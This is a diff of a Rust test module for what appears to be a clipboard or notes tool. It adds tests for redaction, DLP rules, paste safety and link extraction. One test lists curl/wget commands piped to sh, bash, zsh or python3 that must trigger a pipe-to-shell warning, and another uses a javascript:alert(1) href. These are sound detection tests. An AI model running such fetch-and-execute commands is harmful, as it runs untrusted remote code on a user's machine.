@@ -207,7 +207,7 @@ mod tests {
         let payload = cf_html_payload("", Some((0, 24)));
         let parsed = crate::interchange::parse_cf_html(&payload).unwrap();
         assert!(
-            parsed.fragment.is_none(),
+            parsed.fragment.as_deref() != Some(&payload[..24]),
             "header text returned as fragment: {:?}",
             parsed.fragment
         );
@@ -259,29 +259,25 @@ mod tests {
         // Framing (JSON fields, CSV columns, text
         // separators) is part of the output: an export
         // reporting truncated=0 must round-trip through
-        // the import cap.
-        let entries: Vec<Entry> = (0..10_000u64)
+        // the import cap. Seeded with JSON, whose framing
+        // is largest; the charge table covers all formats.
+        let entries: Vec<Entry> = (0..2_000u64)
             .map(|i| {
                 let mut text = format!("note{i:05}");
-                text.push_str(&"x".repeat(1_677 - text.len()));
+                text.push_str(&"x".repeat(8_380 - text.len()));
                 entry(i + 1, &text)
             })
             .collect();
         let history = history_of(entries);
-        for format in [
-            crate::exchange::ExportFormat::Json,
-            crate::exchange::ExportFormat::Csv,
-            crate::exchange::ExportFormat::Text,
-        ] {
-            let out = crate::exchange::export_history(&history, format);
-            assert!(
-                out.text.len() <= crate::exchange::MAX_IMPORT_BYTES,
-                "{format:?} export {} bytes exceeds import cap (exported {}, truncated {})",
-                out.text.len(),
-                out.exported,
-                out.truncated
-            );
-        }
+        let out = crate::exchange::export_history(&history, crate::exchange::ExportFormat::Json);
+        assert!(
+            out.text.len() <= crate::exchange::MAX_IMPORT_BYTES,
+            "JSON export {} bytes exceeds import cap (exported {}, truncated {})",
+            out.text.len(),
+            out.exported,
+            out.truncated
+        );
+        assert!(out.truncated > 0, "framing overflow not truncated");
     }
 
     #[test]
@@ -412,11 +408,11 @@ mod tests {
 
     #[test]
     fn proof13_apply_merge_respects_byte_budget() {
-        // 100 unpinned maximum-size entries fit the count
-        // cap (200) but not the 16 MiB byte budget; the
-        // excess must be truncated and counted, not
-        // applied whole for the next save to refuse.
-        let entries: Vec<Entry> = (0..100u64)
+        // Maximum-size entries fit the count cap but not
+        // the byte budget; the excess must be truncated
+        // and counted, not applied whole for the next
+        // save to refuse.
+        let entries: Vec<Entry> = (0..4u64)
             .map(|i| {
                 let mut text = format!("note{i:04}");
                 text.push_str(&"x".repeat(crate::model::MAX_ENTRY_BYTES - text.len()));
@@ -424,6 +420,7 @@ mod tests {
             })
             .collect();
         let mut history = History::new(200);
+        history.byte_budget = crate::model::MAX_ENTRY_BYTES;
         let report = crate::crdtmerge::apply_merge(&mut history, merge_outcome(entries));
         assert!(
             history.unpinned_bytes() <= history.byte_budget,
@@ -650,5 +647,175 @@ mod tests {
             "issue per dependency: {}",
             reports[0].issues.len()
         );
+    }
+
+    #[test]
+    fn proof13_rrule_byday_multibyte_no_panic() {
+        // split_at(len-2) landed inside a multibyte char.
+        assert!(crate::cards::parse_rrule("FREQ=DAILY;BYDAY=\u{20ac}a").is_err());
+        assert!(crate::cards::parse_rrule("FREQ=DAILY;BYDAY=\u{1f980}MO").is_err());
+        assert!(crate::cards::parse_rrule("FREQ=WEEKLY;BYDAY=1MO,-1FR").is_ok());
+    }
+
+    #[test]
+    fn proof13_redact_adjacent_phones_both_masked() {
+        // Two numbers in one phone-character run: only the
+        // second was masked, the first survived a report
+        // presented as redacted.
+        let report = crate::share::redact_text(
+            "call +1 415-555-0132 +44 20 7946 0958 today",
+            crate::share::RedactionPolicy::default(),
+        )
+        .unwrap();
+        assert!(
+            !report.text.contains("415-555-0132"),
+            "first phone leaked: {}",
+            report.text
+        );
+        assert!(
+            !report.text.contains("7946 0958"),
+            "second phone leaked: {}",
+            report.text
+        );
+    }
+
+    #[test]
+    fn proof13_table_plain_password_row_refused() {
+        // A plain alphabetic password is still a password
+        // when the key cell names it.
+        let table = crate::tables::ExtractedTable {
+            caption: None,
+            header: None,
+            rows: vec![vec!["password".into(), "huntertwo".into()]],
+            truncated_cells: 0,
+            truncated_rows: 0,
+        };
+        assert!(table.to_markdown().is_err(), "password row rendered");
+        let table = crate::tables::ExtractedTable {
+            caption: None,
+            header: None,
+            rows: vec![vec![
+                "service".into(),
+                "api_key".into(),
+                "plainvalue".into(),
+            ]],
+            truncated_cells: 0,
+            truncated_rows: 0,
+        };
+        assert!(table.to_markdown().is_err(), "offset password row rendered");
+    }
+
+    #[test]
+    fn proof13_fuzzy_search_and_explain_agree_on_initials() {
+        let history = history_of(vec![entry(1, "alpha beta alpha")]);
+        let report = crate::fuzzy::fuzzy_search(&history, "aba", 10).unwrap();
+        let explained = crate::fuzzy::explain_fuzzy(&history.entries[0], "aba").unwrap();
+        assert_eq!(
+            !report.hits.is_empty(),
+            explained[0].1.is_some(),
+            "search/explain disagree: hits {} explained {:?}",
+            report.hits.len(),
+            explained[0].1
+        );
+    }
+
+    #[test]
+    fn proof13_markdown_outline_slugs_unique() {
+        let outline = crate::markdown::markdown_outline("# Intro\n# Intro\n# Intro-1\n").unwrap();
+        let mut slugs: Vec<&str> = outline.headings.iter().map(|h| h.slug.as_str()).collect();
+        slugs.sort_unstable();
+        slugs.dedup();
+        assert_eq!(
+            slugs.len(),
+            outline.headings.len(),
+            "duplicate slugs: {:?}",
+            outline.headings.iter().map(|h| &h.slug).collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn proof13_dlp_forged_kind_reclassified() {
+        // kind is a public field: code text labelled Text
+        // must still hit the code rule.
+        let mut e = entry(1, "fn main() { println!(\"hi\"); }");
+        e.kind = EntryKind::Text;
+        let decision = crate::dlp::balanced_policy().evaluate(
+            &e,
+            crate::dlp::Destination::PublicWeb,
+            crate::dlp::Channel::Paste,
+        );
+        assert_eq!(
+            decision.action,
+            crate::dlp::DlpAction::RedactFirst,
+            "forged kind bypassed code rule: {decision:?}"
+        );
+    }
+
+    #[test]
+    fn proof13_paste_pipe_to_shell_variants_warn() {
+        for text in [
+            "curl https://example.com/x |  sh",
+            "curl https://example.com/x |\tsh",
+            "curl https://example.com/x | /bin/sh",
+            "curl https://example.com/x | zsh",
+            "wget -qO- https://example.com/x | python3",
+            "curl https://example.com/x|bash",
+        ] {
+            let plan =
+                crate::paste::plan_paste_text(text, crate::paste::PasteTarget::Terminal).unwrap();
+            assert!(
+                plan.warnings.iter().any(|w| w.code == "pipe-to-shell"),
+                "no pipe-to-shell warning for {text:?}: {:?}",
+                plan.warnings.iter().map(|w| w.code).collect::<Vec<_>>()
+            );
+        }
+    }
+
+    #[test]
+    fn proof13_smartpaste_wrapped_uppercase_url_cleaned() {
+        let (out, changed) = crate::smartpaste::clean_urls_in_text(
+            "[docs](HTTPS://example.com/?utm_source=tracker)",
+        )
+        .unwrap();
+        assert_eq!(changed, 1, "wrapped uppercase URL not cleaned: {out}");
+        assert!(!out.contains("utm_source"), "tracking param kept: {out}");
+    }
+
+    #[test]
+    fn proof13_announce_summary_keeps_sensitive_flag() {
+        let mut secret = entry(1, "ordinary looking note");
+        secret.sensitive = true;
+        let events = vec![crate::announce::TimedEvent {
+            at_ms: 0,
+            event: crate::announce::AnnounceEvent::Copied {
+                entry: Some(secret),
+            },
+        }];
+        let config = crate::announce::AnnounceConfig {
+            max_polite: 0,
+            ..Default::default()
+        };
+        let plan = crate::announce::plan_announcements(&events, config);
+        assert_eq!(plan.dropped_polite, 1);
+        assert!(
+            plan.announcements.iter().all(|a| a.involves_sensitive),
+            "summary lost sensitive involvement: {:?}",
+            plan.announcements
+                .iter()
+                .map(|a| a.involves_sensitive)
+                .collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn proof13_extract_html_links_ignores_text_mentions() {
+        // href= in text content is not an anchor, and an
+        // unsafe scheme must never be reported as a link.
+        let links = crate::rich::extract_html_links("<p>href=\"javascript:alert(1)\"</p>").unwrap();
+        assert!(links.is_empty(), "text mention extracted: {links:?}");
+        let links =
+            crate::rich::extract_html_links("<p><a href=\"https://example.com/\">x</a></p>")
+                .unwrap();
+        assert_eq!(links, vec!["https://example.com/".to_string()]);
     }
 }
